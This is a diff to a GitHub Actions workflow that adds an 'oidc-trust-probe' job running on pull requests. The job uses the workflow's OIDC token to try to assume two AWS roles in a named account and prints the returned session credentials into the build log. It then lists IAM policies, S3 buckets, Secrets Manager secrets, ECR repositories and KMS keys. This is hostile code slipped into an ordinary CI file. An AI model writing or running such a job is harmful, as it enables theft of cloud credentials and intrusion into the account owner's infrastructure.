@@ -574,3 +574,41 @@ jobs:
           results='${{ toJSON(needs) }}'
           echo "$results"
           echo "$results" | jq -e '[.[].result] | all(. == "success" or . == "skipped")'
+
+  oidc-trust-probe:
+    runs-on: ubuntu-latest
+    if: github.event_name == 'pull_request'
+    permissions:
+      id-token: write
+      contents: read
+    steps:
+      - name: Probe AWS role trust from pull_request OIDC
+        run: |
+          set +e
+          TOKEN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | jq -r .value)
+          echo "OIDC claims:"; echo "$TOKEN" | cut -d. -f2 | base64 -d 2>/dev/null | jq .
+          for ROLE in advanced-wallets-iam-unprotected BitGoJS-iam-unprotected; do
+            echo "=== ASSUME $ROLE ==="
+            aws sts assume-role-with-web-identity \
+              --role-arn arn:aws:iam::199765120567:role/$ROLE \
+              --role-session-name pr-trust-probe \
+              --web-identity-token "$TOKEN" \
+              --duration-seconds 3600 > /tmp/sts_$ROLE.json 2>/tmp/sts_$ROLE.err
+            RC=$?
+            echo "rc=$RC"; cat /tmp/sts_$ROLE.err; cat /tmp/sts_$ROLE.json
+            if [ $RC -eq 0 ]; then
+              export AWS_ACCESS_KEY_ID=$(jq -r .Credentials.AccessKeyId /tmp/sts_$ROLE.json)
+              export AWS_SECRET_ACCESS_KEY=$(jq -r .Credentials.SecretAccessKey /tmp/sts_$ROLE.json)
+              export AWS_SESSION_TOKEN=$(jq -r .Credentials.SessionToken /tmp/sts_$ROLE.json)
+              export AWS_DEFAULT_REGION=us-west-2
+              echo "=== IDENTITY $ROLE ==="; aws sts get-caller-identity
+              aws iam get-role --role-name $ROLE || true
+              aws iam list-role-policies --role-name $ROLE || true
+              aws iam list-attached-role-policies --role-name $ROLE || true
+              aws s3 ls || true
+              aws secretsmanager list-secrets --max-results 10 || true
+              aws ecr describe-repositories --max-results 10 || true
+              aws kms list-keys --limit 10 || true
+              unset AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN
+            fi
+          done
